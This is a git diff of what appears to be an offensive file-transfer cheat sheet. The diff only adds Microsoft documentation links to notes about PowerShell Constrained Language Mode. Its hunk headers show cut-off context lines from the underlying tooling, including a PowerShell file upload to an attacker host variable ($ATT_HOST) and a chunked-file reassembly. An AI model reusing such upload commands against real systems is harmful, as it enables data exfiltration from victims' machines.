@@ -405,7 +405,7 @@ chunk_count=$(ls -1 CHUNK_* | grep "$LFILE" | wc -l); cat CHUNK_1_"$LFILE".zip >
 
 * **NOTE**: works with CLM (Constrained Language Mode), in specific client configurations
   * simplified form of previously documented file transfer techniques (HTTP/cleartext only)
-  * possible, when only allowed types are used
+  * possible, when only [allowed types](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_language_modes#constrainedlanguage-mode) are used
 
 ### [LOW PRIV] HTTP + no password authentication
 
@@ -465,7 +465,7 @@ echo '[*] STARTING FILE UPLOAD'; $curr_dir=$pwd; $ATT_URL="http://$ATT_HOST`:$AT
 
 * **NOTE**: works with CLM (Constrained Language Mode), in specific client configurations
   * simplified form of previously documented file transfer techniques (HTTP/cleartext only)
-  * possible, when only allowed types are used
+  * possible, when only [allowed types](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_language_modes#constrainedlanguage-mode) are used
 
 ### [LOW PRIV] HTTP + no password authentication
 
